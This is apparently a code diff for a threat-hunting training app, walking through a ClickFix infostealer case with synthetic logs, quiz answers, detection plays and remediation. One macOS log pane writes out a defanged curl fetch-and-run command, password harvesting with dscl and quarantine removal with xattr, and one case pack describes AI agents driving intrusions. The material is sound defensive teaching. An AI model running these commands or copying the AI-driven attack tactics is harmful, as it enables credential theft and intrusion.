+  panes:[{app:"macOS EDR [synthetic]",cls:"",dr:1,body:`10:58 Terminal -> /bin/zsh -c "$(curl -fsSL hxxp://198.51.100.150/i)"\n10:58 <span class="hi">dscl . -authonly</span> officemgr (repeated until success)\n10:59 password written to /tmp/.pass\n10:59 curl -o /tmp/update ... ; <span class="r">sudo -S xattr -c /tmp/update</span> ; chmod +x ; /tmp/update\n11:00 /tmp/update read the login keychain and browser profiles`}],
+  attacker:{why:"With the real password, the stealer can unlock the keychain (inference).",weakness:"dscl -authonly and xattr -c from a shell started in Terminal is a tight pattern.",next:"Read the keychain and browser stores, then exfiltrate."},
+  reason:{obs:"Password harvesting via dscl, quarantine removal, keychain and browser access.",ori:"macOS stealer via paste-and-run.",rel:{v:"unknown",b:"Different platform, payload and infrastructure from the Windows hosts."},suf:{lvl:70,gap:"Which credentials were in the keychain.",move:"CONTAIN",mv:"Isolate; treat the Mac password and keychain contents as compromised."}},
+  decision:{prompt:"Which response is right for this Mac?",options:[
+    {text:"Delete /tmp/update and close",correct:false,feedback:"The password and keychain contents are already exposed."},
+    {text:"Isolate, remove the payload and /tmp/.pass, reset the Mac password and every credential stored in the keychain and browser, revoke sessions",correct:true,feedback:"Yes. The user typed their real password into the attacker's script."},
+    {text:"Wait for the EDR to finish its scan",correct:false,feedback:"The theft happened at 11:00. Waiting only delays the resets."}]},
+  keypoints:["Mac users get ClickFix too; the lure often shows Windows steps while copying a Mac command (report).","dscl -authonly + xattr -c is the tell."],
+  take:"On macOS: Terminal → curl | sh, dscl -authonly, xattr -c, then keychain access. Reset everything the keychain held.",
+  refs:[["Microsoft, Aug 2025",MS1U]]
+},
+{ phase:"Phase 8 · Sufficiency gate", title:"Contain now, or keep digging?",
+  fw:{kill:"Actions on Objectives",nist:"Containment",peak:"Act",pyramid:"TTPs",diamond:["A","C","I","V"]}, conf:75, gapsOpen:[],
+  newConcept:{term:"Judge per decision",def:"Enough to CONTAIN is not enough to ATTRIBUTE. Contain on confirmed execution plus credential access; you don't need the actor's name for that."},
+  scene:`<p>Four hosts, three delivery paths, one replayed session. ${LEAD_NAME} wants a call.</p>`,
+  panes:[{app:"case board [synthetic]",cls:"note",dr:1,body:`ACO-FRONT-02  Run box   stealer + Run key       session replayed\nACO-BILL-01   Terminal  task + Defender excl.   browser injection\nACO-OPS-03    CrashFix  extension + Run + task  domain discovery\nACO-MAC-02    macOS     keychain read           password typed into script`}],
+  attacker:{why:"Every hour before resets is an hour the stolen sessions work (inference).",next:"Use access before it's revoked."},
+  reason:{obs:"Execution confirmed on four hosts; credential theft on at least three.",ori:"NIST Containment.",rel:{v:"unknown",b:"Whether the four are one campaign doesn't change containment."},suf:{lvl:75,gap:"Scope beyond these four.",move:"CONTAIN",mv:"Isolate, revoke, reset now; scope in parallel."}},
+  decision:{prompt:"Decision?",options:[
+    {text:"Wait until we know whether it's one actor",correct:false,feedback:"Attribution can take weeks. The sessions work now."},
+    {text:"Contain all four now (isolate, revoke sessions, reset credentials) and scope in parallel",correct:true,feedback:"Yes. Contain on what you've confirmed; keep investigating."},
+    {text:"Contain only the host whose session was replayed",correct:false,feedback:"The other three also leaked credentials; replay is a matter of time."}]},
+  keypoints:["Contain on confirmed facts; attribution is a separate question.","Scope runs in parallel with containment."],
+  take:"Sufficiency is per decision: contain now, scope now, attribute later (if ever).",
+  refs:[["NIST SP 800-61r3","https://csrc.nist.gov/pubs/sp/800/61/r3/final"]]
+},
+{ phase:"Phase 9 · Scope", title:"Who else saw the lure?",
+  fw:{kill:"Actions on Objectives",nist:"Detection & Analysis",peak:"Act",pyramid:"Behaviors",diamond:["I","V"]}, conf:80, gapsClose:["lure","persist","creds"],
+  newConcept:{term:"Scope by every key you have",def:"Lure URLs (DNS/proxy), RunMRU contents, WindowsTerminal.exe children, the extension ID, the C2 IPs, and the session-replay IP. Each catches hosts the others miss."},
+  scene:`<p>You run the sweeps across all customers.</p>`,
+  panes:[{app:"scoping results [synthetic]",cls:"",dr:1,body:`DNS/proxy: news.alder-local.example lure   -> 6 hosts visited, 2 pasted (both known)\nRunMRU sweep (LOLBin/URL/CAPTCHA words)    -> 1 more host: command failed (blocked by proxy)\nWindowsTerminal.exe -> encoded PowerShell                -> 0 more\nextension ID sweep                          -> <span class="r">3 more hosts</span> have the fake ad blocker (no crash yet)\nreplay IP 192.0.2.141 in identity logs      -> 1 more user: sessions revoked`}],
+  attacker:{why:"An extension waiting to crash the browser is a foothold that hasn't fired yet (inference).",next:"Trigger the crash lure on the other three."},
+  reason:{obs:"Three more hosts with the extension; one failed attempt; one more replayed user.",ori:"Scope expanded.",rel:{v:"linked",b:"Extension ID shared with ACO-OPS-03: a specific, rare key."},suf:{lvl:80,gap:"None blocking eradication.",move:"ADVANCE",mv:"Remove the extension fleet-wide before it fires."}},
+  decision:{prompt:"The RunMRU sweep found a host where the command failed. What is it?",options:[
+    {text:"A false positive",correct:false,feedback:"The rule matched exactly what it's for; the user really pasted the command."},
+    {text:"A true positive with no compromise: the user pasted it, the proxy blocked the download",correct:true,feedback:"Yes. Note it, confirm nothing else ran, and tell the customer the user needs a word about the lure."},
+    {text:"Proof the RunMRU rule is unreliable",correct:false,feedback:"The opposite: it found an attempt the other sweeps missed. Interesting, though: Microsoft says RunMRU isn't written when the command fails to execute; here the command ran and its download failed."}]},
+  keypoints:["Scope with every key; each catches something different.","An attempt that failed is still a finding."],
+  take:"Scope by lure, RunMRU, Terminal lineage, extension ID and replay IP; remove dormant footholds before they fire.",
+  refs:[["Red Canary TDR",RCU]]
+},
+{ phase:"Phase 10 · Attribution (hold the line)", title:"A technique isn't an actor",
+  fw:{kill:"Actions on Objectives",nist:"Post-Incident Activity",peak:"Act",pyramid:"TTPs",diamond:["A"]}, conf:82, gapsOpen:[],
+  newConcept:{term:"Who uses ClickFix",def:"RH-ISAC (Jul 2026), citing Proofpoint, lists nation-state use by Sandworm, APT28, MuddyWater and Kimsuky alongside criminal kits sold on forums for $250 a month to $1,800 for a lifetime license (report)."},
+  scene:`<p>The customer's owner asks, "Was this the Russians? I read about them on the news."</p>`,
+  panes:[{app:"customer question [synthetic]",cls:"note",dr:1,body:`"Was this the Russians? Do we need to call the FBI?"`}],
+  attacker:{why:"A commodity technique gives cover: many actors, one look (inference).",next:"Nothing changes for the attacker if you guess wrong."},
+  reason:{obs:"Commodity technique; commodity stealers; no actor-specific infrastructure in your evidence.",ori:"Attribution would rest on visibility you don't have.",rel:{v:"unknown",b:"A shared technique is not a link to any named group."},suf:{lvl:82,gap:"Attribution evidence.",move:"HOLD",mv:"State 'actor unknown'; report to law enforcement if the customer wants, without naming a group."}},
+  bias:{risk:"Availability: the news named a group last week.",counter:"Say what the evidence supports: criminal-style stealer activity, actor unknown."},
+  decision:{prompt:"What do you tell the owner?",options:[
+    {text:"\"Likely a nation-state; ClickFix is used by APT28.\"",correct:false,feedback:"Criminal kits sell the same technique. That's availability bias."},
+    {text:"\"We can't say who. It's a common technique used by many criminal groups and some state groups. What matters now is the passwords and sessions we've reset, and here's what's left to do.\"",correct:true,feedback:"Yes. Calibrated, honest and useful. Reporting to law enforcement is their choice; you can help them do it."},
+    {text:"\"Definitely a criminal gang.\"",correct:false,feedback:"More likely, perhaps, but 'definitely' overclaims."}]},
+  keypoints:["Technique ≠ actor.","Calibrated words: suspected, likely, high confidence."],
+  take:"Hold attribution at 'actor unknown' unless you have actor-specific evidence.",
+  refs:[["RH-ISAC, Jul 2026",RHU]]
+},
+{ phase:"Phase 11 · Detection engineering", title:"Turn the case into standing analytics",
+  fw:{kill:"Delivery",nist:"Post-Incident Activity",peak:"Act",pyramid:"TTPs",diamond:["C"]}, conf:86, gapsOpen:[],
+  newConcept:{term:"Analytics that convert",def:"Red Canary's examples: encoded PowerShell with external network connections and executable file creation; explorer.exe starting msiexec with an http(s) address; mshta launched with an http(s) address, which it calls one of its 'easiest and highest-converting' analytics (report)."},
+  scene:`<p>You write plays (see DETECTIONS.md) and baseline them for two weeks.</p>`,
+  panes:[{app:"analytics backlog [synthetic]",cls:"",dr:1,body:`P1 explorer.exe|WindowsTerminal.exe -> shell/LOLBin + URL|cradle|encoded   baseline: admins' Run-box use\nP2 mshta.exe with http(s) in command line                     baseline: near zero\nP3 RunMRU value with LOLBin/URL/CAPTCHA words                 corroborator\nP4 Defender exclusion added by a non-management process       high value\nP5 finger.exe outbound                                       near zero\nP6 macOS: dscl -authonly or xattr -c from a Terminal shell   near zero\nP7 session ID reused from a new IP with token-satisfied MFA  identity`}],
+  attacker:{why:"The cache-smuggling variant (Oct 2026) pre-loads the script into the browser cache so no download is visible (report, via Cybersecurity News).",next:"Keep removing visible downloads from the chain."},
+  reason:{obs:"Seven plays across endpoint, registry and identity.",ori:"Detection engineering from the case.",rel:{v:"n/a",b:"—"},suf:{lvl:86,gap:"Baselines.",move:"ADVANCE",mv:"Tune, then promote to production."}},
+  decision:{prompt:"The October 2026 variant hides the download in the browser cache. Which play still catches it?",options:[
+    {text:"Only a network-download play",correct:false,feedback:"That's exactly what the cache trick avoids."},
+    {text:"P1 (lineage + content) and follow-on plays such as a script host or PowerShell creating a scheduled task within minutes",correct:true,feedback:"Yes. The command is still pasted into the Run box and still starts cmd and wscript; the reported chain also creates a scheduled task (report)."},
+    {text:"None; it's undetectable",correct:false,feedback:"The paste and the persistence are still there."}]},
+  keypoints:["Lineage + content + follow-on beats any single signal.","Baseline admin Run-box use before you alert on it."],
+  take:"Seven plays; P1 and P4 carry the most weight; P3 corroborates.",
+  refs:[["Red Canary TDR",RCU],["Cybersecurity News, Oct 2026",CSNU]]
+},
+{ phase:"Phase 12 · Containment / Eradication", title:"Remove every foothold, then reset and verify",
+  fw:{kill:"Actions on Objectives",nist:"Eradication & Recovery",peak:"Act",pyramid:"TTPs",diamond:["V"]}, conf:92, gapsOpen:[],
+  newConcept:{term:"Order matters",def:"Scope first; isolate; remove every persistence entry and payload; then kill processes (or a watchdog restarts them); then reset passwords and revoke sessions; then verify after a reboot."},
+  scene:`<p>You write the remediation plan for the customer's approval.</p>`,
+  panes:[{app:"remediation plan [synthetic]",cls:"note",dr:1,body:`1 isolate 4 hosts (done)          5 reset passwords saved in each browser\n2 remove extension x4 hosts       6 revoke sessions: frontdesk1 + 1 more user\n3 remove Run values, tasks,       7 remove inbox rule "."; review sent mail\n  Defender exclusion, payloads    8 block 203.0.113.45, 198.51.100.77, 192.0.2.66,\n4 kill payload processes            198.51.100.150; outbound TCP 79\n9 reboot; re-check Autoruns, tasks, exclusions; watch 72 h`}],
+  attacker:{why:"Any foothold you miss is a way back (inference).",next:"Re-phish the same users if nothing changes."},
+  reason:{obs:"Plan covers host, identity and network.",ori:"Eradication.",rel:{v:"n/a",b:"—"},suf:{lvl:92,gap:"Customer approval.",move:"ADVANCE",mv:"Execute in one change window."}},
+  decision:{prompt:"Why remove the task before killing the payload process?",options:[
+    {text:"It doesn't matter",correct:false,feedback:"A task that runs every 5 minutes restarts what you killed."},
+    {text:"So nothing restarts what you kill",correct:true,feedback:"Yes. Remove persistence first, then kill, then verify."},
+    {text:"Killing first preserves evidence",correct:false,feedback:"Collect evidence before either step; the order of removal is about restarts."}]},
+  keypoints:["Persistence first, processes second, credentials third, verify last.","Every step goes in the ticket with a time and an approver."],
+  take:"Remove all footholds in one window, reset and revoke, verify after reboot.",
+  refs:[["Microsoft, Feb 2026",MS2U]]
+},
+{ phase:"Phase 13 · Post-incident · loops", title:"Make the paste harder to do",
+  fw:{kill:"Delivery",nist:"Post-Incident Activity",peak:"Act",pyramid:"TTPs",diamond:["V"]}, conf:95, gapsOpen:[], gapsClose:["attrib"],
+  newConcept:{term:"Hardening the reports recommend",def:"Microsoft: remove the Run dialog by Group Policy where users don't need it; use App Control to block PowerShell launched from Run; turn on PowerShell script block logging; configure Windows Terminal to warn on multi-line pastes; enable attack surface reduction rules and SmartScreen (report). RH-ISAC adds blocking mshta with AppLocker or WDAC and PowerShell Constrained Language Mode, and training users never to paste into Run, Terminal or Script Editor (report). (The attribution gap closes as 'held: actor unknown'.)"},
+  scene:`<p>The customer asks what would stop this next time.</p>`,
+  panes:[{app:"recommendations [synthetic]",cls:"note",dr:1,body:`now:   user note: "No real CAPTCHA asks you to paste anything"\n       block mshta.exe; PowerShell script block logging on\n30d:   remove Run box for front-desk and billing roles (GPO)\n       Terminal multi-line paste warning; ASR rules\n       allowlist browser extensions\n90d:   stop saving passwords in browsers; move to a password manager\n       session lifetime and token protection review`}],
+  attacker:{why:"They'll move to whatever path is still open (inference).",next:"New lure wording; Explorer address bar or Terminal if Run is gone."},
+  reason:{obs:"Controls mapped to each path.",ori:"Lessons learned.",rel:{v:"n/a",b:"—"},suf:{lvl:95,gap:"Owner sign-off.",move:"ADVANCE",mv:"Track the 30/90-day items in the customer review."}},
+  decision:{prompt:"Which single change would have prevented the most damage in this case?",options:[
+    {text:"Blocking the lure domain",correct:false,feedback:"Gone tomorrow."},
+    {text:"Not saving passwords in the browser, plus shorter session lifetimes",correct:true,feedback:"Arguably yes: the stealers' value came from saved passwords and live sessions. Run-box removal and user training reduce the odds; this reduces the payoff. Reasonable people could pick either."},
+    {text:"Buying a second EDR",correct:false,feedback:"The EDR saw it. The damage came from what the browser held."}]},
+  keypoints:["Reduce the odds (no Run box, training) and the payoff (no saved passwords, short sessions).","Feed every finding back into the hunts (F3EAD)."],
+  take:"Harden the paste paths, shrink what a stealer can take, and keep the plays running.",
+  refs:[["Microsoft, Aug 2025",MS1U],["RH-ISAC, Jul 2026",RHU]],
+  debrief:true
+}
+];
+
+const EX_TYPES=[
+ {id:"distill",name:"Distill the direction",diff:"Foundational",task:"Turn the input into ONE queryable hunt: behavior, hypothesis, data source, scope, hit-vs-miss.",
+  approach:["Strip to the BEHAVIOR, not the IOC.","State a testable hypothesis ('a NON-X process does Y').","Name the data source that confirms/refutes.","Scope it: time window + host/user set.","Define hit vs. miss.","Check it's rare-when-malicious AND baseline-able."]},
+ {id:"relevance",name:"Relevance call",diff:"Foundational",task:"Two artifacts — linked, unknown, or unrelated? State the BASIS and what would disprove it.",
+  approach:["List linkage keys present: host·user·lineage·time·hash·config-infra·capability signature·rare TTP.","One match = lead; several INDEPENDENT = linked.","Name what would DISPROVE the link.","Verdict + basis in one sentence."]},
+ {id:"sufficiency",name:"Sufficiency gate (ACH)",diff:"Intermediate",task:"Given partial evidence: enough to CONTAIN? ERADICATE? ATTRIBUTE? Justify.",
+  approach:["List rival hypotheses (espionage/crime/pentest/FP).","Seek evidence that DISPROVES each.","Judge PER DECISION, not once.","Name the gap + next move.","Avoid early action AND paralysis."]},
+ {id:"infer",name:"Infer the intent (behavioral inference)",diff:"Intermediate",task:"From the evidence, infer the attacker's likely goal and NEXT move — disciplined, not a guess.",
+  approach:["State the inference as a hypothesis ('they likely want X, next they'd do Y').","CITE the specific behavior it rests on (not a vibe).","Assign a CALIBRATED confidence (low/moderate/high) + why.","Name what would DISPROVE it.","Flag availability bias: am I pattern-matching to a case I just read? Could a benign/different actor explain this?","Turn it into action: which detection would you pre-position for that next move?"]},
+ {id:"bias",name:"Spot the bias",diff:"Intermediate",task:"A colleague states the conclusion below. Identify which bias(es) may be at play and the counter-move.",
+  approach:["Name the bias (confirmation / anchoring / availability / base-rate neglect).","Explain WHY the conclusion overreaches the evidence.","Prescribe the counter: seek disconfirming evidence, run ACH, consider base rates, demand independent corroboration.","Rewrite the conclusion with calibrated confidence."]},
+ {id:"sitrep",name:"SITREP to the Hunt Lead",diff:"Foundational",task:`3 lines to ${LEAD_NAME}: (1) what you know + confidence, (2) what you're doing, (3) decision needed / ETA.`,
+  approach:["Line 1 — what we know, calibrated confidence word.","Line 2 — current action.","Line 3 — decision needed or ETA. Bottom line first, no jargon dump."]},
+ {id:"scope",name:"Scope & data sources",diff:"Intermediate",task:"For the key hypothesis, list telemetry that PROVES/REFUTES it — and the gaps you can't see.",
+  approach:["Map hypothesis → source: EDR/Sysmon, IIS/web, proxy/DNS, identity, netflow, edge/appliance, cloud audit.","Call out what you CAN'T see + how you'd get it.","Name the single most decisive query first.","Set a timebox."]},
+ {id:"pyramid",name:"Climb the Pyramid",diff:"Advanced",task:"A fragile IOC is handed to you. Raise the hunt to a durable TTP-level detection.",
+  approach:["Ask what BEHAVIOR produced the IOC.","Write the detection on the behavior/TTP.","Key on the most evasion-resistant field.","State one way they could still evade — accept it or not."]},
+ {id:"logit",name:"Log it (structured intel)",diff:"Foundational",task:"Decompose the scenario into the case-log schema: vector, execution/LOLBin, C2, persistence, ATT&CK IDs, Diamond vertices, durable fingerprint, confidence, ruled-out hypotheses. Then say which PRIOR entry you'd reference.",
+  approach:["Fill the fixed fields (enumerated where possible) — not free text.","Tag ATT&CK IDs and the four Diamond vertices.","Record the DURABLE fingerprint (the thing that survives tool swaps).","Record what you RULED OUT (ACH residue).","Say which existing entry shares a durable field — then treat the match as a lead to test, not a verdict."]}
+];
+const EX_PACKS=[
+ {id:"clickfix",name:"ClickFix → infostealer (Run box, Terminal, CrashFix, macOS)",diff:"Foundational",
+  intel:'"A fake CAPTCHA tells the user to paste a command to \'verify\'. On Windows the command runs PowerShell from the Run box, or from Windows Terminal (Win+X, I) in a newer variant; on a Mac it runs in Terminal and asks for the user\'s password. The payload is usually an infostealer that takes browser passwords and session cookies, and some variants add a Run key, a scheduled task or a Defender exclusion."',
+  exec:'"An employee says a website asked them to paste something into a box to prove they\'re human. Our antivirus says it\'s cleaned. Are we fine?"',
+  vector:"Drive-by / fake CAPTCHA (ClickFix)",c2:"HTTP(S)",twist:"The user runs it themselves; RunMRU only covers the Run-box path, and a cleaned host doesn't revoke stolen sessions.",
+  hash:"fake-sha256 of stealer (illustrative)",ip:"203.0.113.45 (illustrative)",
+  biasclaim:'"RunMRU is empty and the AV is clean, so nothing happened."',
+  src:"Microsoft (Aug 2025; Feb 2026) / Red Canary TDR / RH-ISAC (Jul 2026)"},
+ {id:"agentic",name:"GTG-1002 + PROMPTFLUX (AI-orchestrated intrusion + model-in-the-loop malware)",diff:"Advanced",
+  intel:'"A state-sponsored group runs an AI coding agent inside its own framework to scan, exploit, harvest credentials and sort stolen data across about thirty targets, with humans approving only a few decisions. Separately, a VBScript dropper asks an LLM API to rewrite it for antivirus evasion and saves each new version to the Startup folder."',
+  exec:'"I read AI is hacking companies by itself now. Should we block ChatGPT and Gemini for everyone?"',
+  vector:"Agent-driven scanning + self-written exploits (B); lure 'installer' script (A)",c2:"Attacker-run agent framework (B); script host calling an LLM API (A)",twist:"Hashes are nearly worthless (code regenerates) and tempo alone is ambiguous; the durable signals are the calling process and the burst-pause rhythm.",
+  hash:"fake-sha256 that changes every hour (illustrative)",ip:"198.51.100.23 (illustrative)",
+  biasclaim:'"It used an AI agent just like GTG-1002, so it\'s the same Chinese group."',
+  src:"Anthropic (Nov 2025) / Google GTIG (Nov 2025)"},
+ {id:"midnightblizzard",name:"Midnight Blizzard / APT29 (cloud identity + OAuth)",diff:"Advanced",
+  intel:'"A Russian state actor password-sprays a legacy no-MFA account, abuses a legacy OAuth app to mint new malicious apps + a consent user, grants itself Exchange full_access_as_app, and reads corporate mailboxes over EWS — all from residential-proxy IPs."',
+  exec:'"The news says Russia read Microsoft\'s own email through OAuth. Are WE exposed in our tenant?"',
+  vector:"Password spray on a legacy no-MFA cloud account",c2:"OAuth app / service principal to Exchange (EWS)",twist:"No malware anywhere — the breach lives entirely in identity + consent logs; residential proxies defeat IOC-based detection.",
+  hash:"n/a (identity-layer)",ip:"residential-proxy sign-in (illustrative, 203.0.113.0/24)",
+  biasclaim:'"Every endpoint is clean and EDR is green, so there\'s no incident."',
+  src:"Microsoft MSTIC / CISA ED 24-02 / MITRE ATT&CK G0016 (2024)"},
+ {id:"squidoor",name:"Squidoor / FinalDraft (CL-STA-0049)",diff:"Intermediate",
+  intel:'"A suspected Chinese APT exploits unpatched IIS, drops a web shell, and runs a renamed cdb.exe that reflectively loads an in-memory backdoor using Outlook/Graph Drafts for C2."',
+  exec:'"Are our web servers and our Microsoft 365 exposed to this Squidoor thing?"',
+  vector:"Unpatched public IIS → web shell",c2:"Outlook/Graph dead-drop + 10-channel mesh",twist:"Most implants are internal-only; one unpatched host carried it.",
+  hash:"fake-sha256 of config.ini (illustrative)",ip:"203.0.113.44 (illustrative)",
+  biasclaim:'"This is definitely the APT from that report I read last week — the Outlook C2 trick is their signature, so it\'s the same group."',
+  src:"Unit 42 / Elastic (REF7707)"},
+ {id:"salttyphoon",name:"Salt Typhoon (telecom / edge routers)",diff:"Advanced",
+  intel:'"A PRC actor exploits known Cisco IOS XE flaws on provider edge routers, lives off the land on the device, and builds GRE tunnels for years-long covert collection."',
+  exec:'"The news says China is in the phone companies. Could something be living in our routers?"',
+  vector:"Edge router N-day (e.g. CVE-2023-20198)",c2:"Multi-hop pivots / GRE tunneling",twist:"No EDR on the router — evidence is in device configs, NetFlow, syslog.",
+  hash:"n/a (network-layer)",ip:"malicious GRE peer (illustrative)",
+  biasclaim:'"Our NetFlow looks normal, so we\'re clean."',
+  src:"CISA/NSA/FBI AA25-239A (Aug 2025)"},
+ {id:"scatteredspider",name:"Scattered Spider (help-desk social engineering)",diff:"Intermediate",
+  intel:'"Actors phone the IT help desk impersonating an employee, get an MFA/password reset, take over an SSO account, use legit RMM tools to move, and deploy ransomware on ESXi."',
+  exec:'"Our help desk got a weird call about a password reset. Should we worry?"',
+  vector:"Help-desk social engineering + SIM swap",c2:"Legit RMM / tunneling tools",twist:"Initial access is a phone call — endpoint tools miss it; identity logs are the witness.",
+  hash:"n/a (LOTL)",ip:"RMM tunnel endpoint (illustrative)",
+  biasclaim:'"No malware fired on any endpoint, so this was just a user forgetting their password."',
+  src:"CISA/FBI advisory (updated Jul 2025)"},
+ {id:"akira",name:"Akira ransomware (SonicWall SSLVPN)",diff:"Intermediate",
+  intel:'"Akira affiliates log into SonicWall SSL VPN (CVE-2024-40766), recon fast, and exfil ~2GB over SSH to a rare external IP hours before encryption."',
+  exec:'"Our VPN had a CVE. How fast could they hit us, and would we see data leaving?"',
+  vector:"SonicWall SSLVPN (CVE-2024-40766)",c2:"RDP/VPN + SSH exfil to rare IP",twist:"Exfil happens BEFORE encryption, in hours — byte-counts say data left, not what.",
+  hash:"fake-sha256 of encryptor (illustrative)",ip:"rare SSH exfil IP (illustrative)",
+  biasclaim:'"They encrypted us Friday night, so the breach started Friday night."',
+  src:"S-RM / Darktrace / Rapid7 (2025)"},
+ {id:"toolshell",name:"ToolShell (SharePoint RCE chain)",diff:"Advanced",
+  intel:'"Unauth RCE (CVE-2025-53770/53771) on on-prem SharePoint: w3wp.exe spawns cmd→powershell, drops spinstall0.aspx in LAYOUTS, steals the MachineKey for fileless re-entry even after the shell is removed."',
+  exec:'"We patched SharePoint. Are we actually safe now?"',
+  vector:"SharePoint ToolShell (CVE-2025-53770)",c2:"Web shell + stolen MachineKey",twist:"Patching isn\'t enough — rotate MachineKeys or they re-enter fileless.",
+  hash:"publicly-reported compiled shell (verify in source)",ip:"exploit source (illustrative)",
+  biasclaim:'"We removed spinstall0.aspx and patched, so eradication is complete."',
+  src:"MSRC / Eye Security / Unit 42 (Jul 2025)"},
+ {id:"dprkdev",name:"DPRK 'Contagious Interview' (developer supply chain)",diff:"Advanced",
+  intel:'"North Korean actors lure developers with fake coding tests / trojanized npm packages, steal credentials and GitHub identities, and propagate through trusted developer workflows."',
+  exec:'"An engineer got a suspicious take-home coding test. Could that risk our source code?"',
+  vector:"Trojanized dev package / fake interview",c2:"Attacker infra via dev tooling",twist:"The victim is a trusted developer identity — risk propagates downstream to everyone who trusts their commits.",
+  hash:"fake-sha256 of malicious package (illustrative)",ip:"npm-staged C2 (illustrative)",
+  biasclaim:'"It\'s just one developer\'s laptop — contained to them."',
+  src:"DPRK IT-worker / Contagious Interview reporting (2025–26)"}
+
+];
+const COMPLICATIONS=["You're remote with limited tooling — logs only, no console on the host.","The exec is anxious from a headline — manage expectations while you work.","No EDR on the affected asset; only network + appliance logs.","It's 4:55pm Friday — containment windows matter.","Logs only go back 14 days; part of the timeline is gone.","The client insists it's a false positive.","Another team already 'cleaned it' — verify eradication.","One decisive query's budget before standup. Spend it well."];
+const LEAD_TASKS={distill:["\"The one-line hunt, not the headline.\"","\"What will you actually query? Behavior.\""],relevance:["\"Same incident or two things? Basis?\"","\"Linked or coincidence? One sentence.\""],sufficiency:["\"Contain now or keep digging?\"","\"Enough to brief the CISO? Justify.\""],infer:["\"Where do they go next? And how sure are you?\"","\"Get ahead of them — what do we pre-position?\""],bias:["\"Gut-check that conclusion before I repeat it upstairs.\"","\"Is that evidence, or is that a story we like?\""],sitrep:["\"SITREP in three lines — I brief up in ten.\"","\"Bottom line first.\""],scope:["\"What proves this, and what can't we see?\"","\"Your most decisive query?\""],pyramid:["\"This hash changes tomorrow — give me durable.\"","\"Take it up the pyramid.\""],logit:["\"Log it properly so the next shift can match it.\"","\"Which past case does this rhyme with?\""]};
+
+/* ================= CASE LOG DATA ================= */
+const VECTORS=["AI-agent-driven scanning + exploitation","Removable media / network share","Public-facing app exploit (web/IIS/SharePoint)","VPN / edge appliance exploit","Phishing / malicious attachment","Help-desk social engineering / SIM swap","Trojanized package / supply chain","Valid accounts / stolen credentials","Drive-by / fake CAPTCHA (ClickFix)","Other / unknown"];
+const C2S=["Attacker-run AI agent framework","Script host calling an LLM API","HTTP(S)","DNS tunneling","ICMP tunneling","Cloud/SaaS dead-drop (Outlook/Graph)","Paste-site dead-drop","Reverse TCP/UDP","Legitimate RMM tool","SSH / custom tunnel","Other / unknown"];
+const PERSISTS=["Startup folder script","Web shell","Scheduled task","Service / driver","Registry Run key","Valid accounts","Stolen token / machine key","Rogue VM / cloud resource","Other / none observed"];
+const SECTORS=["Government","Defense","Telecommunications","Aviation","Education","Financial","Healthcare","Manufacturing","Technology / software","Energy / critical infra","Other"];
+let LOG=[]; let lastFind=null;
+
+/* ================= RENDER: WALKTHROUGH ================= */
+let i=0, view='def'; const seen=new Set(); const openGaps=new Set(),closedGaps=new Set(); let prevFw=null;
+const card=document.getElementById('card'),fwstrip=document.getElementById('fwstrip'),bar=document.getElementById('bar'),counter=document.getElementById('counter'),prevBtn=document.getElementById('prev'),nextBtn=document.getElementById('next'),stepsEl=document.getElementById('steps'),confNum=document.getElementById('confNum'),confBar=document.getElementById('confBar'),gapsEl=document.getElementById('gaps');
+
+function buildSteps(){stepsEl.innerHTML=S.map((t,idx)=>{const lp=/↻/.test(t.phase)?'<span class="lp">↻</span>':'';const nm=t.phase.replace(/^Phase [\d0]+ · /,'').replace(/ *↻/,'').replace(/^Mission Brief · .*/,'Mission Brief');return `<li data-idx="${idx}"><span class="n">${idx+1}</span><span>${nm}</span>${lp}</li>`;}).join('');stepsEl.querySelectorAll('li').forEach(li=>li.addEventListener('click',()=>{i=+li.dataset.idx;render();}));}
+function recomputeGaps(){openGaps.clear();closedGaps.clear();for(let k=0;k<=i;k++){(S[k].gapsOpen||[]).forEach(g=>openGaps.add(g));(S[k].gapsClose||[]).forEach(g=>{closedGaps.add(g);openGaps.delete(g);});}}
+function renderGaps(){const all=[...openGaps].map(id=>({id,c:0})).concat([...closedGaps].map(id=>({id,c:1})));if(!all.length){gapsEl.innerHTML='<li class="closed">None open — case closed</li>';return;}gapsEl.innerHTML=all.map(g=>{const d=GAPS.find(x=>x.id===g.id);return `<li class="${g.c?'closed':''}"><span>${g.c?'✓':'●'}</span><span>${d?d.text:g.id}</span></li>`;}).join('');}
+function renderFw(t){const d=t.fw.diamond||[];const dv=['A','C','I','V'].map(x=>`<span class="dv ${d.includes(x)?'on':''}">${x}</span>`).join('');const cells=[['Kill Chain',t.fw.kill],['NIST IR',t.fw.nist],['PEAK',t.fw.peak],['Pyramid of Pain',t.fw.pyramid]];let h=cells.map(c=>{const ch=prevFw&&prevFw[c[0]]!==c[1];return `<div class="fw ${ch?'changed':''}"><div class="k">${c[0]}</div><div class="v">${c[1]}</div></div>`;}).join('');h+=`<div class="fw"><div class="k">Diamond (A·C·I·V)</div><div class="diamond">${dv}</div></div>`;fwstrip.innerHTML=h;prevFw={'Kill Chain':t.fw.kill,'NIST IR':t.fw.nist,'PEAK':t.fw.peak,'Pyramid of Pain':t.fw.pyramid};}
+function paneHTML(p){return `<div class="win ${p.cls||''}"><div class="bar"><div class="dots"><i class="dr"></i><i class="dy"></i><i class="dg"></i></div><div class="app"><b>${p.app}</b></div></div><pre>${p.body}</pre></div>`;}
+function leadHTML(l){return `<div class="lead"><div class="ava">${LEAD_INIT}</div><div class="body"><div class="who">${LEAD_NAME} <span class="role">· ${LEAD_ROLE}</span>${l.tag?`<span class="tag">${l.tag}</span>`:''}</div><div class="msg">${l.msg}</div></div></div>`;}
+function atkHTML(a){let r='';if(a.goal)r+=`<div class="arow"><div class="lbl">Operator goal</div><div class="txt">${a.goal}</div></div>`;if(a.why)r+=`<div class="arow"><div class="lbl">Why this move / method</div><div class="txt">${a.why}</div></div>`;if(a.recon)r+=`<div class="arow"><div class="lbl">What recon told them</div><div class="txt">${a.recon}</div></div>`;if(a.weakness)r+=`<div class="arow"><div class="lbl">Weakness they rely on</div><div class="txt">${a.weakness}</div></div>`;if(a.next)r+=`<div class="arow nextmv"><div class="lbl">Next move — what YOU pre-empt</div><div class="txt">${a.next}</div></div>`;return `<div class="atkpanel"><div class="ah">Attacker's-eye view — plausible operator reasoning (inference, not a confession)</div><div class="ab">${r}</div></div>`;}
+function reasonHTML(r){return `<div class="reason"><div class="rh">Analyst reasoning — Observe · Orient · Relevance · Sufficiency</div><div class="rb">
+   <div class="rrow"><div class="lbl obs">Observe</div><div class="txt">${r.obs}</div></div>
+   <div class="rrow"><div class="lbl ori">Orient</div><div class="txt">${r.ori}</div></div>
